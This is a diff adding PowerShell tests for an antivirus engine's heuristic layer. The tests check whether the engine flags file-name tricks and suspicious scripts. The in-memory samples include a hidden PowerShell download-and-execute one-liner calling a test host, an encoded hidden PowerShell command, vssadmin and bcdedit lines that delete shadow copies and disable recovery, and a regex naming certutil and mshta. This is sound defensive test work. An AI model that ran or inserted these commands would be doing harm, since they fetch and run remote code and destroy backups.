@@ -86,6 +86,21 @@ try{
     Assert-That ([int]$sh.Files -ge 4 -and @($sh.Found).Count -ge 2) ("Folder scan counts files and collects finds ({0} files, {1} found)." -f $sh.Files,@($sh.Found).Count)
 }finally{ Remove-Item -LiteralPath $box -Recurse -Force -ErrorAction SilentlyContinue }
 
+# Heuristics (layer 4). Samples live only in memory and their words are split, so nothing on disk looks like malware.
+$hz=New-Object YumScan.Engine; $A=[Text.Encoding]::ASCII; $ps='pow'+'ershell'; $mz=[byte[]](@(0x4D,0x5A)+(,0)*200)
+function Get-HeurThreat([string]$Name,[byte[]]$Bytes){ $h=@($hz.ScanBytes($Name,$Bytes) | Where-Object { $_.Layer -eq 'heuristic' }); if($h.Count){ $h[0].Threat }else{ '' } }
+Assert-That ((Get-HeurThreat 'invoice.pdf.exe' $mz) -eq 'YUMRAM.Heur.NameTrick.DoubleExtension') 'A program named like a document is suspicious.'
+Assert-That ((Get-HeurThreat ('photo'+[char]0x202E+'gpj.exe') $mz) -eq 'YUMRAM.Heur.NameTrick.RightToLeft') 'A right-to-left trick in a file name is suspicious.'
+Assert-That ((Get-HeurThreat 'invoice.pdf.txt' $A.GetBytes('text')) -eq '') 'A plain text file with a dotted name is not.'
+Assert-That ((Get-HeurThreat 'run.bat' $A.GetBytes($ps+' -nop -w hid'+'den -c "IE'+'X (New-Object Net.Web'+'Client).Download'+'String(''http://x.test/a'')"')) -eq 'YUMRAM.Heur.Suspicious.Script') 'A hidden download-and-run one-liner is suspicious.'
+Assert-That ((Get-HeurThreat 'enc.cmd' $A.GetBytes($ps+' -NoProfile -WindowStyle Hid'+'den -e'+'nc '+('QQBCAEMA'*10))) -eq 'YUMRAM.Heur.Suspicious.Script') 'A hidden encoded PowerShell command is suspicious.'
+Assert-That ((Get-HeurThreat 'wipe.bat' $A.GetBytes('vss'+'admin dele'+'te shad'+'ows /all /quiet'+"`r`n"+'bcd'+'edit /set {default} recovery'+'enabled no')) -eq 'YUMRAM.Heur.Suspicious.Script') 'Deleting shadow copies and recovery is suspicious.'
+Assert-That ((Get-HeurThreat 'install.ps1' $A.GetBytes('irm https://get.scoop.sh | i'+'ex')) -eq '') 'A well-known installer one-liner alone is not suspicious.'
+Assert-That ((Get-HeurThreat 'admin.ps1' $A.GetBytes("Invoke-WebRequest -Uri `$u -OutFile `$f`r`nStart-Process `$f -Wait")) -eq '') 'Downloading on one line and starting on another is not suspicious.'
+Assert-That ((Get-HeurThreat 'tool.ps1' $A.GetBytes('$rx=''(?i)\bcert'+'util(\.exe)?\b.*-url'+'cache|\bmsh'+'ta\b.*http''; iwr $u | i'+'ex')) -eq '') 'A detection pattern listing these commands is not a command.'
+$hz.UseHeuristics=$false
+Assert-That ((Get-HeurThreat 'invoice.pdf.exe' $mz) -eq '') 'Heuristics can be switched off.'
+
 # No false alarm on Windows' own programs (a sample; the full check is Tools\Compare-ScanEngines.ps1 -Clean).
 $sh=[hashtable]::Synchronized(@{Cancel=$false})
 $sample=@(Get-ChildItem (Join-Path $env:windir 'System32') -Filter *.exe -File | Select-Object -First 150 | ForEach-Object { $_.FullName })
